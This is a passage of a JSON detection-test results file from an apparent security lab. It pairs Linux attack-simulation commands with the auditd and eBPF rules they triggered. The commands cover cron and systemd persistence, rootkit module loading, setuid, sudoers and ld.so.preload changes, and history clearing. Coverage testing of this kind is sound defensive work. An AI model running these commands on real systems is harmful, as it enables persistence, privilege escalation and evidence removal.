+          "sample": "{\"EventTime\": \"1797640475.198\", \"Session\": \"442\", \"Uid\": \"0\", \"User\": \"root\", \"ProcessId\": \"5577\", \"ParentProcessId\": \"5575\", \"Image\": \"/usr/bin/crontab\", \"OriginalArgv0\": \"crontab\", \"CommandLine\": \"crontab /tmp/persistevil\", \"CurrentDirectory\": \"/tmp/lab-work\", \"ParentImage\": \"/usr/bin/dash\", \"ParentCommandLine\": \"sh -c crontab -l > /tmp/notevil\\necho \\\"* * * * * /tmp/evil.sh\\\" > /tmp/persistevil && crontab /tmp/persistevil\", \"Comm\": \"crontab\"}",
+          "sensor": "auditd",
+          "maps_to_test": true
+        }
+      ]
+    },
+    {
+      "id": "T1053.003-cron-d",
+      "technique": "T1053.003",
+      "technique_name": "Scheduled Task/Job: Cron",
+      "tactic": "persistence",
+      "source": "art",
+      "guid": "078e69eb-d9fb-450e-b9d0-2e118217c846",
+      "test_name": "Cron - Add script to /etc/cron.d folder",
+      "variant": false,
+      "command": "echo \"echo '*/5     *       *       *       *       root    echo \"Hello from Atomic Red Team\"' > /tmp/atomic.log\" > /etc/cron.d/persistevil\n",
+      "session": "444",
+      "exit": 0,
+      "outcome": "detected",
+      "detected_by": [
+        "auditd"
+      ],
+      "rules_fired": [
+        {
+          "rule_id": "5588695f-c780-55b2-8cc1-077b8b1e6d43",
+          "title": "Cron Configuration Written",
+          "level": "medium",
+          "techniques": [
+            "T1053.003"
+          ],
+          "kind": "detection",
+          "events": 1,
+          "sample": "{\"EventTime\": \"1797640476.214\", \"Session\": \"444\", \"Uid\": \"0\", \"User\": \"root\", \"ProcessId\": \"5580\", \"Image\": \"/usr/bin/dash\", \"Comm\": \"sh\", \"Key\": \"cron\", \"Syscall\": \"openat\", \"Operation\": \"create\", \"TargetFilename\": \"/etc/cron.d/persistevil\", \"Success\": \"yes\"}",
+          "sensor": "auditd",
+          "maps_to_test": true
+        }
+      ]
+    },
+    {
+      "id": "T1053.003-python-cron-d",
+      "technique": "T1053.003",
+      "technique_name": "Scheduled Task/Job: Cron",
+      "tactic": "persistence",
+      "source": "custom",
+      "guid": "",
+      "test_name": "write /etc/cron.d entry from python",
+      "variant": true,
+      "command": "python3 -c \"open('/etc/cron.d/lab-py-persist','w').write('*/5 * * * * root /tmp/evil.sh\\n')\"\n",
+      "session": "446",
+      "exit": 0,
+      "outcome": "detected",
+      "detected_by": [
+        "auditd"
+      ],
+      "rules_fired": [
+        {
+          "rule_id": "5588695f-c780-55b2-8cc1-077b8b1e6d43",
+          "title": "Cron Configuration Written",
+          "level": "medium",
+          "techniques": [
+            "T1053.003"
+          ],
+          "kind": "detection",
+          "events": 1,
+          "sample": "{\"EventTime\": \"1797640477.242\", \"Session\": \"446\", \"Uid\": \"0\", \"User\": \"root\", \"ProcessId\": \"5584\", \"Image\": \"/usr/bin/python3.13\", \"Comm\": \"python3\", \"Key\": \"cron\", \"Syscall\": \"openat\", \"Operation\": \"create\", \"TargetFilename\": \"/etc/cron.d/lab-py-persist\", \"Success\": \"yes\"}",
+          "sensor": "auditd",
+          "maps_to_test": true
+        }
+      ]
+    },
+    {
+      "id": "T1136.001-useradd",
+      "technique": "T1136.001",
+      "technique_name": "Create Account: Local Account",
+      "tactic": "persistence",
+      "source": "art",
+      "guid": "40d8eabd-e394-46f6-8785-b9bfa1d011d2",
+      "test_name": "Create a user account on a Linux system",
+      "variant": false,
+      "command": "useradd -M -N -r -s /bin/bash -c evil_account evil_user\n",
+      "session": "448",
+      "exit": 0,
+      "outcome": "detected",
+      "detected_by": [
+        "auditd"
+      ],
+      "rules_fired": [
+        {
+          "rule_id": "ecc87722-1d4e-515f-9801-88f1f19808a9",
+          "title": "Local Account Created",
+          "level": "medium",
+          "techniques": [
+            "T1136.001"
+          ],
+          "kind": "detection",
+          "events": 1,
+          "sample": "{\"EventTime\": \"1797640478.274\", \"Session\": \"448\", \"type\": \"ADD_USER\", \"exe\": \"/usr/sbin/useradd\", \"uid\": \"0\", \"auid\": \"0\", \"pid\": \"5587\", \"op\": \"adding user\", \"res\": \"success\", \"addr\": \"?\", \"hostname\": \"?\", \"terminal\": \"?\"}",
+          "sensor": "auditd",
+          "maps_to_test": true
+        },
+        {
+          "rule_id": "2144bafd-19c5-5ed4-b357-8823b5f191d9",
+          "title": "File Timestamps Set to Explicit Values",
+          "level": "low",
+          "techniques": [
+            "T1070.006"
+          ],
+          "kind": "detection",
+          "events": 2,
+          "sample": "{\"EventTime\": \"1797640478.274\", \"Session\": \"448\", \"Uid\": \"0\", \"User\": \"root\", \"ProcessId\": \"5587\", \"Image\": \"/usr/sbin/useradd\", \"Comm\": \"useradd\", \"Key\": \"time_mod\", \"Syscall\": \"utimensat\", \"Operation\": \"set_time\", \"TargetFilename\": \"/etc/passwd-\", \"ExplicitTimes\": \"true\", \"Success\": \"yes\"}",
+          "sensor": "auditd",
+          "maps_to_test": false
+        }
+      ]
+    },
+    {
+      "id": "T1098.004-rewrite-keys",
+      "technique": "T1098.004",
+      "technique_name": "Account Manipulation: SSH Authorized Keys",
+      "tactic": "persistence",
+      "source": "art",
+      "guid": "342cc723-127c-4d3a-8292-9c0c6b4ecadc",
+      "test_name": "Modify SSH Authorized Keys",
+      "variant": false,
+      "command": "if [ -f ~/.ssh/authorized_keys ]; then ssh_authorized_keys=$(cat ~/.ssh/authorized_keys); echo \"$ssh_authorized_keys\" > ~/.ssh/authorized_keys; fi;\n",
+      "session": "450",
+      "exit": 0,
+      "outcome": "detected",
+      "detected_by": [
+        "auditd"
+      ],
+      "rules_fired": [
+        {
+          "rule_id": "2e4da3e5-ec7f-53c7-be42-682d77bd9baf",
+          "title": "SSH authorized_keys Modified",
+          "level": "medium",
+          "techniques": [
+            "T1098.004"
+          ],
+          "kind": "detection",
+          "events": 1,
+          "sample": "{\"EventTime\": \"1797640479.302\", \"Session\": \"450\", \"Uid\": \"0\", \"User\": \"root\", \"ProcessId\": \"5601\", \"Image\": \"/usr/bin/dash\", \"Comm\": \"sh\", \"Key\": \"ssh_keys\", \"Syscall\": \"openat\", \"Operation\": \"truncate\", \"TargetFilename\": \"/root/.ssh/authorized_keys\", \"Success\": \"yes\"}",
+          "sensor": "auditd",
+          "maps_to_test": true
+        }
+      ]
+    },
+    {
+      "id": "T1543.002-unit-file",
+      "technique": "T1543.002",
+      "technique_name": "Create or Modify System Process: Systemd Service",
+      "tactic": "persistence",
+      "source": "art",
+      "guid": "d9e4f24f-aa67-4c6e-bcbf-85622b697a7c",
+      "test_name": "Create Systemd Service",
+      "variant": false,
+      "command": "echo \"[Unit]\" > /etc/systemd/system/art-systemd-service.service\necho \"Description=Atomic Red Team Systemd Service\" >> /etc/systemd/system/art-systemd-service.service\necho \"\" >> /etc/systemd/system/art-systemd-service.service\necho \"[Service]\" >> /etc/systemd/system/art-systemd-service.service\necho \"Type=simple\"\necho \"ExecStart=/bin/touch /tmp/art-systemd-execstart-marker\" >> /etc/systemd/system/art-systemd-service.service\necho \"ExecStartPre=/bin/touch /tmp/art-systemd-execstartpre-marker\" >> /etc/systemd/system/art-systemd-service.service\necho \"ExecStartPost=/bin/touch /tmp/art-systemd-execstartpost-marker\" >> /etc/systemd/system/art-systemd-service.service\necho \"ExecReload=/bin/touch /tmp/art-systemd-execreload-marker\" >> /etc/systemd/system/art-systemd-service.service\necho \"ExecStop=/bin/touch /tmp/art-systemd-execstop-marker\" >> /etc/systemd/system/art-systemd-service.service\necho \"ExecStopPost=/bin/touch /tmp/art-systemd-execstoppost-marker\" >> /etc/systemd/system/art-systemd-service.service\necho \"\" >> /etc/systemd/system/art-systemd-service.service\necho \"[Install]\" >> /etc/systemd/system/art-systemd-service.service\necho \"WantedBy=default.target\" >> /etc/systemd/system/art-systemd-service.service\nsystemctl daemon-reload\nsystemctl enable art-systemd-service.service\nsystemctl start art-systemd-service.service\n",
+      "session": "452",
+      "exit": 1,
+      "outcome": "detected",
+      "detected_by": [
+        "auditd"
+      ],
+      "rules_fired": [
+        {
+          "rule_id": "ef408805-25fe-5d92-9948-c67e28b1d239",
+          "title": "Systemd Unit File Written",
+          "level": "medium",
+          "techniques": [
+            "T1543.002"
+          ],
+          "kind": "detection",
+          "events": 13,
+          "sample": "{\"EventTime\": \"1797640480.322\", \"Session\": \"452\", \"Uid\": \"0\", \"User\": \"root\", \"ProcessId\": \"5604\", \"Image\": \"/usr/bin/bash\", \"Comm\": \"bash\", \"Key\": \"systemd\", \"Syscall\": \"openat\", \"Operation\": \"create\", \"TargetFilename\": \"/etc/systemd/system/art-systemd-service.service\", \"Success\": \"yes\"}",
+          "sensor": "auditd",
+          "maps_to_test": true
+        }
+      ]
+    },
+    {
+      "id": "T1546.004-bashrc",
+      "technique": "T1546.004",
+      "technique_name": "Event Triggered Execution: Unix Shell Configuration Modification",
+      "tactic": "persistence",
+      "source": "art",
+      "guid": "0a898315-4cfa-4007-bafe-33a4646d115f",
+      "test_name": "Add command to .bashrc",
+      "variant": false,
+      "command": "echo 'echo \"Hello from Atomic Red Team T1546.004\" > /tmp/T1546.004' >> ~/.bashrc\n",
+      "session": "454",
+      "exit": 0,
+      "outcome": "detected",
+      "detected_by": [
+        "auditd"
+      ],
+      "rules_fired": [
+        {
+          "rule_id": "0ef00284-5ac2-5ac7-b19b-879448e0e5c3",
+          "title": "Shell Startup File Modified",
+          "level": "medium",
+          "techniques": [
+            "T1546.004"
+          ],
+          "kind": "detection",
+          "events": 1,
+          "sample": "{\"EventTime\": \"1797640481.366\", \"Session\": \"454\", \"Uid\": \"0\", \"User\": \"root\", \"ProcessId\": \"5611\", \"Image\": \"/usr/bin/dash\", \"Comm\": \"sh\", \"Key\": \"shell_profile\", \"Syscall\": \"openat\", \"Operation\": \"append\", \"TargetFilename\": \"/root/.bashrc\", \"Success\": \"yes\"}",
+          "sensor": "auditd",
+          "maps_to_test": true
+        }
+      ]
+    },
+    {
+      "id": "T1546.004-etc-profile",
+      "technique": "T1546.004",
+      "technique_name": "Event Triggered Execution: Unix Shell Configuration Modification",
+      "tactic": "persistence",
+      "source": "art",
+      "guid": "694b3cc8-6a78-4d35-9e74-0123d009e94b",
+      "test_name": "Append to the system shell profile",
+      "variant": false,
+      "command": "echo '# Hello from Atomic Red Team T1546.004' >> /etc/profile\n",
+      "session": "456",
+      "exit": 0,
+      "outcome": "detected",
+      "detected_by": [
+        "auditd"
+      ],
+      "rules_fired": [
+        {
+          "rule_id": "0ef00284-5ac2-5ac7-b19b-879448e0e5c3",
+          "title": "Shell Startup File Modified",
+          "level": "medium",
+          "techniques": [
+            "T1546.004"
+          ],
+          "kind": "detection",
+          "events": 1,
+          "sample": "{\"EventTime\": \"1797640482.386\", \"Session\": \"456\", \"Uid\": \"0\", \"User\": \"root\", \"ProcessId\": \"5615\", \"Image\": \"/usr/bin/dash\", \"Comm\": \"sh\", \"Key\": \"shell_profile\", \"Syscall\": \"openat\", \"Operation\": \"append\", \"TargetFilename\": \"/etc/profile\", \"Success\": \"yes\"}",
+          "sensor": "auditd",
+          "maps_to_test": true
+        }
+      ]
+    },
+    {
+      "id": "T1037.004-rc-local",
+      "technique": "T1037.004",
+      "technique_name": "Boot or Logon Initialization Scripts: RC Scripts",
+      "tactic": "persistence",
+      "source": "art",
+      "guid": "126f71af-e1c9-405c-94ef-26a47b16c102",
+      "test_name": "rc.local",
+      "variant": false,
+      "command": "filename='/etc/rc.local';if [ ! -f $filename ];then sudo touch $filename;else sudo cp $filename /etc/rc.local.original;fi\n[ \"$(uname)\" = 'FreeBSD' ] && alias python3=python3.9 && printf '#\\!/usr/local/bin/bash' | sudo tee /etc/rc.local || printf '#!/bin/bash' | sudo tee /etc/rc.local\necho \"\\npython3 -c \\\"import os, base64;exec(base64.b64decode('aW1wb3J0IG9zCm9zLnBvcGVuKCdlY2hvIGF0b21pYyB0ZXN0IGZvciBtb2RpZnlpbmcgcmMubG9jYWwgPiAvdG1wL1QxMDM3LjAwNC5yYy5sb2NhbCcpCgo='))\\\"\" | sudo tee -a /etc/rc.local\nprintf 'exit 0' | sudo tee -a /etc/rc.local\nsudo chmod +x /etc/rc.local\n",
+      "session": "458",
+      "exit": 0,
+      "outcome": "detected",
+      "detected_by": [
+        "auditd"
+      ],
+      "rules_fired": [
+        {
+          "rule_id": "657163c5-2bcf-57d5-b3fc-4692e60edc72",
+          "title": "RC Boot Script Written",
+          "level": "high",
+          "techniques": [
+            "T1037.004"
+          ],
+          "kind": "detection",
+          "events": 5,
+          "sample": "{\"EventTime\": \"1797640483.410\", \"Session\": \"458\", \"Uid\": \"0\", \"User\": \"root\", \"ProcessId\": \"5620\", \"Image\": \"/usr/bin/touch\", \"Comm\": \"touch\", \"Key\": \"sysv_init\", \"Syscall\": \"openat\", \"Operation\": \"create\", \"TargetFilename\": \"/etc/rc.local\", \"Success\": \"yes\"}",
+          "sensor": "auditd",
+          "maps_to_test": true
+        },
+        {
+          "rule_id": "5c0bc1c2-c545-5543-a5c4-e6cbbbe752f9",
+          "title": "Base64 Decoding on the Command Line",
+          "level": "low",
+          "techniques": [
+            "T1140"
+          ],
+          "kind": "detection",
+          "events": 1,
+          "sample": "{\"EventTime\": \"1797640483.402\", \"Session\": \"458\", \"Uid\": \"0\", \"User\": \"root\", \"ProcessId\": \"5618\", \"ParentProcessId\": \"5159\", \"Image\": \"/usr/bin/dash\", \"OriginalArgv0\": \"sh\", \"CommandLine\": \"sh -c filename='/etc/rc.local';if [ ! -f $filename ];then sudo touch $filename;else sudo cp $filename /etc/rc.local.original;fi\\n[ \\\"$(uname)\\\" = 'FreeBSD' ] && alias python3=python3.9 && printf '#\\\\!/usr/local/bin/bash' | sudo tee /etc/rc.local || printf '#!/bin/bash' | sudo tee /etc/rc.local\\necho \\\"\\\\npython3 -c \\\\\\\"import os, base64;exec(base64.b64decode('aW1wb3J0IG9zCm9zLnBvcGVuKCdlY2hvIGF0b21pYyB0ZXN",
+          "sensor": "auditd",
+          "maps_to_test": false
+        }
+      ]
+    },
+    {
+      "id": "T1053.002-at-job",
+      "technique": "T1053.002",
+      "technique_name": "Scheduled Task/Job: At",
+      "tactic": "persistence",
+      "source": "art",
+      "guid": "7266d898-ac82-4ec0-97c7-436075d0d08e",
+      "test_name": "At - Schedule a job",
+      "variant": false,
+      "command": "echo \"echo Hello from Atomic Red Team\" | at now + 1 minute",
+      "session": "462",
+      "exit": 0,
+      "outcome": "detected",
+      "detected_by": [
+        "auditd"
+      ],
+      "rules_fired": [
+        {
+          "rule_id": "b0bad258-0014-52ca-88d2-d194b50d374b",
+          "title": "At Job Scheduled",
+          "level": "medium",
+          "techniques": [
+            "T1053.002"
+          ],
+          "kind": "detection",
+          "events": 3,
+          "sample": "{\"EventTime\": \"1797640484.494\", \"Session\": \"462\", \"Uid\": \"0\", \"User\": \"root\", \"ProcessId\": \"5650\", \"Image\": \"/usr/bin/at\", \"Comm\": \"at\", \"Key\": \"cron\", \"Syscall\": \"openat\", \"Operation\": \"write\", \"TargetFilename\": \"/var/spool/cron/atjobs/.SEQ\", \"Success\": \"yes\"}",
+          "sensor": "auditd",
+          "maps_to_test": true
+        },
+        {
+          "rule_id": "5588695f-c780-55b2-8cc1-077b8b1e6d43",
+          "title": "Cron Configuration Written",
+          "level": "medium",
+          "techniques": [
+            "T1053.003"
+          ],
+          "kind": "detection",
+          "events": 3,
+          "sample": "{\"EventTime\": \"1797640484.494\", \"Session\": \"462\", \"Uid\": \"0\", \"User\": \"root\", \"ProcessId\": \"5650\", \"Image\": \"/usr/bin/at\", \"Comm\": \"at\", \"Key\": \"cron\", \"Syscall\": \"openat\", \"Operation\": \"write\", \"TargetFilename\": \"/var/spool/cron/atjobs/.SEQ\", \"Success\": \"yes\"}",
+          "sensor": "auditd",
+          "maps_to_test": false
+        }
+      ]
+    },
+    {
+      "id": "T1547.006-insmod-from-tmp",
+      "technique": "T1547.006",
+      "technique_name": "Boot or Logon Autostart Execution: Kernel Modules and Extensions",
+      "tactic": "persistence",
+      "source": "custom",
+      "guid": "",
+      "test_name": "insmod a module from /tmp",
+      "variant": false,
+      "command": "insmod /tmp/lab_rootkit.ko\nexit 0\n",
+      "session": "465",
+      "exit": 0,
+      "outcome": "detected",
+      "detected_by": [
+        "auditd"
+      ],
+      "rules_fired": [
+        {
+          "rule_id": "a94b88ca-6f5c-5863-9ab1-7ca0071c06ed",
+          "title": "Kernel Module Load Syscall",
+          "level": "medium",
+          "techniques": [
+            "T1547.006"
+          ],
+          "kind": "detection",
+          "events": 2,
+          "sample": "{\"EventTime\": \"1797640485.514\", \"Session\": \"465\", \"type\": \"SYSCALL\", \"key\": \"kmod\", \"SYSCALL\": \"finit_module\", \"success\": \"no\", \"exe\": \"/usr/bin/kmod\", \"comm\": \"insmod\", \"uid\": \"0\", \"auid\": \"0\", \"pid\": \"5658\", \"ppid\": \"5657\", \"a0\": \"3\", \"a1\": \"U\\ufffd-)\\ufffdR\", \"a2\": \"0\", \"a3\": \"\\u007f\\ufffd\\ufffd ;\"}",
+          "sensor": "auditd",
+          "maps_to_test": true
+        },
+        {
+          "rule_id": "96c42b4f-1cb2-51f9-8efb-f322fec9ff68",
+          "title": "Kernel Module Loaded from Outside the Module Tree",
+          "level": "high",
+          "techniques": [
+            "T1547.006"
+          ],
+          "kind": "detection",
+          "events": 1,
+          "sample": "{\"EventTime\": \"1797640485.514\", \"Session\": \"465\", \"Uid\": \"0\", \"User\": \"root\", \"ProcessId\": \"5658\", \"ParentProcessId\": \"5657\", \"Image\": \"/usr/bin/kmod\", \"OriginalArgv0\": \"insmod\", \"CommandLine\": \"insmod /tmp/lab_rootkit.ko\", \"CurrentDirectory\": \"/tmp/lab-work\", \"ParentImage\": \"/usr/bin/dash\", \"ParentCommandLine\": \"sh -c insmod /tmp/lab_rootkit.ko\\nexit 0\", \"Comm\": \"insmod\"}",
+          "sensor": "auditd",
+          "maps_to_test": true
+        }
+      ]
+    },
+    {
+      "id": "T1098.007-usermod-sudo",
+      "technique": "T1098.007",
+      "technique_name": "Account Manipulation: Additional Local or Domain Groups",
+      "tactic": "persistence",
+      "source": "custom",
+      "guid": "",
+      "test_name": "usermod -aG sudo",
+      "variant": false,
+      "command": "usermod -aG sudo labops\n",
+      "session": "467",
+      "exit": 0,
+      "outcome": "detected",
+      "detected_by": [
+        "auditd"
+      ],
+      "rules_fired": [
+        {
+          "rule_id": "b90b0ecc-eb2a-5855-8ca6-95ad649949a7",
+          "title": "Account Added to a Privileged Group",
+          "level": "high",
+          "techniques": [
+            "T1098.007"
+          ],
+          "kind": "detection",
+          "events": 1,
+          "sample": "{\"EventTime\": \"1797640486.530\", \"Session\": \"467\", \"Uid\": \"0\", \"User\": \"root\", \"ProcessId\": \"5662\", \"ParentProcessId\": \"5661\", \"Image\": \"/usr/sbin/usermod\", \"OriginalArgv0\": \"usermod\", \"CommandLine\": \"usermod -aG sudo labops\", \"CurrentDirectory\": \"/tmp/lab-work\", \"ParentImage\": \"/usr/bin/dash\", \"ParentCommandLine\": \"sh -c usermod -aG sudo labops\", \"Comm\": \"usermod\"}",
+          "sensor": "auditd",
+          "maps_to_test": true
+        },
+        {
+          "rule_id": "0e366b5b-9810-5091-bbbb-696b781654e5",
+          "title": "Account Added to a Group (shadow utilities)",
+          "level": "low",
+          "techniques": [
+            "T1098.007"
+          ],
+          "kind": "detection",
+          "events": 1,
+          "sample": "{\"EventTime\": \"1797640486.534\", \"Session\": \"467\", \"type\": \"USER_CHAUTHTOK\", \"exe\": \"/usr/sbin/usermod\", \"uid\": \"0\", \"auid\": \"0\", \"pid\": \"5662\", \"op\": \"adding user to group\", \"acct\": \"labops\", \"res\": \"success\", \"addr\": \"?\", \"hostname\": \"?\", \"terminal\": \"?\"}",
+          "sensor": "auditd",
+          "maps_to_test": true
+        },
+        {
+          "rule_id": "2144bafd-19c5-5ed4-b357-8823b5f191d9",
+          "title": "File Timestamps Set to Explicit Values",
+          "level": "low",
+          "techniques": [
+            "T1070.006"
+          ],
+          "kind": "detection",
+          "events": 2,
+          "sample": "{\"EventTime\": \"1797640486.534\", \"Session\": \"467\", \"Uid\": \"0\", \"User\": \"root\", \"ProcessId\": \"5662\", \"Image\": \"/usr/sbin/usermod\", \"Comm\": \"usermod\", \"Key\": \"time_mod\", \"Syscall\": \"utimensat\", \"Operation\": \"set_time\", \"TargetFilename\": \"/etc/group-\", \"ExplicitTimes\": \"true\", \"Success\": \"yes\"}",
+          "sensor": "auditd",
+          "maps_to_test": false
+        }
+      ]
+    },
+    {
+      "id": "T1548.001-chmod-setuid",
+      "technique": "T1548.001",
+      "technique_name": "Abuse Elevation Control Mechanism: Setuid and Setgid",
+      "tactic": "privilege-escalation",
+      "source": "art",
+      "guid": "759055b3-3885-4582-a8ec-c00c9d64dd79",
+      "test_name": "Set a SetUID flag on file",
+      "variant": false,
+      "command": "sudo touch /tmp/evilBinary\nsudo chown root /tmp/evilBinary\nsudo chmod u+xs /tmp/evilBinary\n",
+      "session": "469",
+      "exit": 0,
+      "outcome": "detected",
+      "detected_by": [
+        "auditd"
+      ],
+      "rules_fired": [
+        {
+          "rule_id": "c8a1f778-562e-598d-8a89-61eb319cf121",
+          "title": "Setuid or Setgid Bit Set",
+          "level": "high",
+          "techniques": [
+            "T1548.001"
+          ],
+          "kind": "detection",
+          "events": 1,
+          "sample": "{\"EventTime\": \"1797640487.582\", \"Session\": \"469\", \"Uid\": \"0\", \"User\": \"root\", \"ProcessId\": \"5682\", \"Image\": \"/usr/bin/chmod\", \"Comm\": \"chmod\", \"Key\": \"perm_mod\", \"Syscall\": \"fchmodat\", \"Operation\": \"chmod\", \"TargetFilename\": \"/tmp/evilBinary\", \"NewMode\": \"4744\", \"Success\": \"yes\"}",
+          "sensor": "auditd",
+          "maps_to_test": true
+        }
+      ]
+    },
+    {
+      "id": "T1548.001-setcap",
+      "technique": "T1548.001",
+      "technique_name": "Abuse Elevation Control Mechanism: Setuid and Setgid",
+      "tactic": "privilege-escalation",
+      "source": "art",
+      "guid": "1ac3272f-9bcf-443a-9888-4b1d3de785c1",
+      "test_name": "Provide the SetUID capability to a file",
+      "variant": false,
+      "command": "touch /tmp/evilBinary\nsudo setcap cap_setuid=ep /tmp/evilBinary\n",
+      "session": "471",
+      "exit": 0,
+      "outcome": "detected",
+      "detected_by": [
+        "auditd"
+      ],
+      "rules_fired": [
+        {
+          "rule_id": "b671db33-a086-56bf-a865-4889527a3bc0",
+          "title": "Dangerous File Capability Granted",
+          "level": "high",
+          "techniques": [
+            "T1548.001"
+          ],
+          "kind": "detection",
+          "events": 1,
+          "sample": "{\"EventTime\": \"1797640488.614\", \"Session\": \"471\", \"Uid\": \"0\", \"User\": \"root\", \"ProcessId\": \"5689\", \"ParentProcessId\": \"5688\", \"Image\": \"/usr/sbin/setcap\", \"OriginalArgv0\": \"setcap\", \"CommandLine\": \"setcap cap_setuid=ep /tmp/evilBinary\", \"CurrentDirectory\": \"/tmp/lab-work\", \"ParentImage\": \"/usr/bin/sudo\", \"ParentCommandLine\": \"sudo setcap cap_setuid=ep /tmp/evilBinary\", \"Comm\": \"setcap\"}",
+          "sensor": "auditd",
+          "maps_to_test": true
+        }
+      ]
+    },
+    {
+      "id": "T1548.003-tty-tickets",
+      "technique": "T1548.003",
+      "technique_name": "Abuse Elevation Control Mechanism: Sudo and Sudo Caching",
+      "tactic": "privilege-escalation",
+      "source": "art",
+      "guid": "91a60b03-fb75-4d24-a42e-2eb8956e8de1",
+      "test_name": "Disable tty_tickets for sudo caching",
+      "variant": false,
+      "command": "sudo sh -c \"echo Defaults \"'!'\"tty_tickets >> /etc/sudoers\"\nsudo visudo -c -f /etc/sudoers\n",
+      "session": "473",
+      "exit": 0,
+      "outcome": "detected",
+      "detected_by": [
+        "auditd"
+      ],
+      "rules_fired": [
+        {
+          "rule_id": "197ac3d8-45d9-5c02-b3f1-5dee8482e677",
+          "title": "Sudoers Modified",
+          "level": "high",
+          "techniques": [
+            "T1548.003"
+          ],
+          "kind": "detection",
+          "events": 1,
+          "sample": "{\"EventTime\": \"1797640489.638\", \"Session\": \"473\", \"Uid\": \"0\", \"User\": \"root\", \"ProcessId\": \"5694\", \"Image\": \"/usr/bin/dash\", \"Comm\": \"sh\", \"Key\": \"sudoers\", \"Syscall\": \"openat\", \"Operation\": \"append\", \"TargetFilename\": \"/etc/sudoers\", \"Success\": \"yes\"}",
+          "sensor": "auditd",
+          "maps_to_test": true
+        }
+      ]
+    },
+    {
+      "id": "T1574.006-ld-so-preload",
+      "technique": "T1574.006",
+      "technique_name": "Hijack Execution Flow: Dynamic Linker Hijacking",
+      "tactic": "stealth",
+      "source": "art",
+      "guid": "39cb0e67-dd0d-4b74-a74b-c072db7ae991",
+      "test_name": "Shared Library Injection via /etc/ld.so.preload",
+      "variant": false,
+      "command": "sudo sh -c 'echo /tmp/T1574006.so > /etc/ld.so.preload'\n",
+      "session": "477",
+      "exit": 0,
+      "outcome": "detected",
+      "detected_by": [
+        "auditd"
+      ],
+      "rules_fired": [
+        {
+          "rule_id": "ec8b78db-000c-503c-bdca-00a90e7ef434",
+          "title": "Dynamic Linker Preload File Written",
+          "level": "critical",
+          "techniques": [
+            "T1574.006"
+          ],
+          "kind": "detection",
+          "events": 1,
+          "sample": "{\"EventTime\": \"1797640490.726\", \"Session\": \"477\", \"Uid\": \"0\", \"User\": \"root\", \"ProcessId\": \"5706\", \"Image\": \"/usr/bin/dash\", \"Comm\": \"sh\", \"Key\": \"ld_preload\", \"Syscall\": \"openat\", \"Operation\": \"create\", \"TargetFilename\": \"/etc/ld.so.preload\", \"Success\": \"yes\"}",
+          "sensor": "auditd",
+          "maps_to_test": true
+        }
+      ]
+    },
+    {
+      "id": "T1574.006-ld-preload-env",
+      "technique": "T1574.006",
+      "technique_name": "Hijack Execution Flow: Dynamic Linker Hijacking",
+      "tactic": "stealth",
+      "source": "custom",
+      "guid": "",
+      "test_name": "LD_PRELOAD on one command",
+      "variant": true,
+      "command": "LD_PRELOAD=/tmp/T1574006.so /bin/ls /tmp >/dev/null\n",
+      "session": "480",
+      "exit": 0,
+      "outcome": "detected",
+      "detected_by": [
+        "ebpf"
+      ],
+      "rules_fired": [
+        {
+          "rule_id": "4c3054ae-f341-5051-9027-358e3f60c2e8",
+          "title": "LD_PRELOAD or LD_AUDIT Pointing Outside System Library Folders (eBPF)",
+          "level": "high",
+          "techniques": [
+            "T1574.006"
+          ],
+          "kind": "detection",
+          "events": 1,
+          "sample": "{\"EventTime\": \"1797640491.771584\", \"Session\": \"480\", \"Kind\": \"exec_env\", \"ProcessId\": \"5715\", \"ParentProcessId\": \"5714\", \"Uid\": \"0\", \"Comm\": \"sh\", \"Detail\": \"LD_PRELOAD=/tmp/T1574006.so\", \"TargetPath\": \"/bin/ls\", \"EnvVar\": \"LD_PRELOAD\"}",
+          "sensor": "ebpf",
+          "maps_to_test": true
+        }
+      ]
+    },
+    {
+      "id": "T1070.003-rm-history",
+      "technique": "T1070.003",
+      "technique_name": "Indicator Removal: Clear Command History",
+      "tactic": "stealth",
+      "source": "art",
+      "guid": "a934276e-2be5-4a36-93fd-98adbb5bd4fc",
+      "test_name": "Clear Bash history (rm)",
+      "variant": false,
+      "command": "rm ~/.bash_history\n",
+      "session": "483",
+      "exit": 0,
+      "outcome": "detected",
+      "detected_by": [
+        "auditd"
+      ],
+      "rules_fired": [
+        {
+          "rule_id": "920d77fe-5c1d-5560-aee2-e79796918f07",
+          "title": "Shell History File Deleted, Truncated or Linked Away",
+          "level": "high",
+          "techniques": [
+            "T1070.003"
+          ],
+          "kind": "detection",
+          "events": 1,
+          "sample": "{\"EventTime\": \"1797640492.794\", \"Session\": \"483\", \"Uid\": \"0\", \"User\": \"root\", \"ProcessId\": \"5720\", \"Image\": \"/usr/bin/rm\", \"Comm\": \"rm\", \"Key\": \"history\", \"Syscall\": \"unlinkat\", \"Operation\": \"delete\", \"TargetFilename\": \"/root/.bash_history\", \"Success\": \"yes\"}",
+          "sensor": "auditd",
+          "maps_to_test": true
+        }
+      ]
+    },
+    {
+      "id": "T1070.003-ln-devnull",
+      "technique": "T1070.003",
+      "technique_name": "Indicator Removal: Clear Command History",
+      "tactic": "stealth",
+      "source": "art",
+      "guid": "23d348f3-cc5c-4ba9-bd0a-ae09069f0914",
+      "test_name": "Clear Bash history (ln dev/null)",
+      "variant": false,
+      "command": "ln -sf /dev/null ~/.bash_history\n",
+      "session": "485",
+      "exit": 0,
+      "outcome": "detected",
+      "detected_by": [
+        "auditd"
+      ],
+      "rules_fired": [
+        {
+          "rule_id": "920d77fe-5c1d-5560-aee2-e79796918f07",
+          "title": "Shell History File Deleted, Truncated or Linked Away",
+          "level": "high",
+          "techniques": [
+            "T1070.003"
+          ],
+          "kind": "detection",
+          "events": 1,
+          "sample": "{\"EventTime\": \"1797640493.818\", \"Session\": \"485\", \"Uid\": \"0\", \"User\": \"root\", \"ProcessId\": \"5723\", \"Image\": \"/usr/bin/ln\", \"Comm\": \"ln\", \"Key\": \"history\", \"Syscall\": \"renameat\", \"Operation\": \"rename_to\", \"TargetFilename\": \"/root/.bash_history\", \"Success\": \"yes\"}",
+          "sensor": "auditd",
+          "maps_to_test": true
+        }
+      ]
+    },
+    {
+      "id": "T1070.003-history-c",
+      "technique": "T1070.003",
+      "technique_name": "Indicator Removal: Clear Command History",
+      "tactic": "stealth",
+      "source": "art",
+      "guid": "7e6721df-5f08-4370-9255-f06d8a77af4c",
+      "test_name": "Clear history of a bunch of shells",
+      "variant": true,
+      "command": "unset HISTFILE\nexport HISTFILESIZE=0\nhistory -c\n",
+      "session": "487",
+      "exit": 0,
+      "outcome": "detected",
+      "detected_by": [
+        "ebpf"
+      ],
+      "rules_fired": [
+        {
